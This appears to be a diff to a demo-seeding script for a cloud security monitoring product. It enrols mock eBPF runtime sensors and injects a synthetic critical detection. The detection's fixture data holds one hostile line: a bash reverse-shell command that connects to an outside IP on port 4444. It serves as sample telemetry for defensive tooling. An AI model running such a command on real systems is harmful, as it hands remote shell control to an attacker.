@@ -26,7 +26,8 @@ import sys
 sys.path.insert(0, "/app")
 sys.path.insert(0, os.path.dirname(os.path.dirname(os.path.dirname(os.path.abspath(__file__)))))
 
-from engine import aws_cdr, aws_correlate, aws_deepplane
+import time as _time
+from engine import aws_cdr, aws_correlate, aws_deepplane, aws_sensor
 from engine.aws_graph import SecurityGraph
 
 DEV = "111111111111"
@@ -340,6 +341,36 @@ def main() -> int:
     svc._recompute_account_verdicts(DEV, svc.get_graph(DEV))   # rank it against the graph
     ia = svc.image_assurance(DEV)
     print(f"image assurance (dev): {ia['counts']['failed']} blocked / {ia['counts']['total']} image(s)")
+
+    # P2 #1: owned eBPF runtime sensors (opt-in SKU). Enable the entitlement on the demo
+    # workspace, enroll a small fleet, and push one runtime detection so it folds into an
+    # incident. Heartbeats use REAL time so the health badges are live (freshness is a
+    # wall-clock concept, unlike the deterministic scan epoch).
+    try:
+        svc.set_owned_sensor_entitlement("ws-default", True)
+    except Exception:
+        pass
+    rt = int(_time.time())
+    _fleet = [
+        ({"sensor_id": "sensor-prod-web", "hostname": "dev-web", "instance_id": "i-dev",
+          "platform": "linux-ebpf", "version": "1.4.2", "status": "active"}, rt),
+        ({"sensor_id": "sensor-k8s-api", "hostname": "dev-api", "pod_name": "api",
+          "pod_namespace": "payments", "platform": "kubernetes", "version": "1.4.2",
+          "status": "active"}, rt),
+        ({"sensor_id": "sensor-legacy", "hostname": "legacy-batch", "instance_id": "i-legacy",
+          "platform": "linux-ebpf", "version": "1.3.0", "status": "active"}, rt - 5 * 86400),
+        ({"sensor_id": "sensor-cache", "hostname": "dev-cache", "instance_id": "i-cache",
+          "platform": "ecs", "version": "1.4.2", "status": "degraded"}, rt),
+    ]
+    for enroll, last in _fleet:
+        f = aws_sensor.enrollment_fields(enroll, workspace_id="ws-default", epoch=rt - 5 * 86400)
+        svc.state.upsert_owned_sensor(DEV, enroll["sensor_id"], f, last)
+    svc.ingest_detection(DEV, source="owned-sensor", events=[{
+        "id": "ebpf-rshell-1", "type": "process_exec", "severity": "CRITICAL",
+        "title": "reverse shell spawned via curl|bash", "instance_id": "i-dev",
+        "technique": "T1059", "tactic": "execution",
+        "process": {"name": "bash", "pid": 8080, "cmdline": "bash -i >& /dev/tcp/203.0.113.5/4444"}}])
+    print("seeded owned sensors (dev): 4 enrolled + 1 runtime detection")
 
     _seed_detections(svc, graphs)
     _seed_behavior(svc)
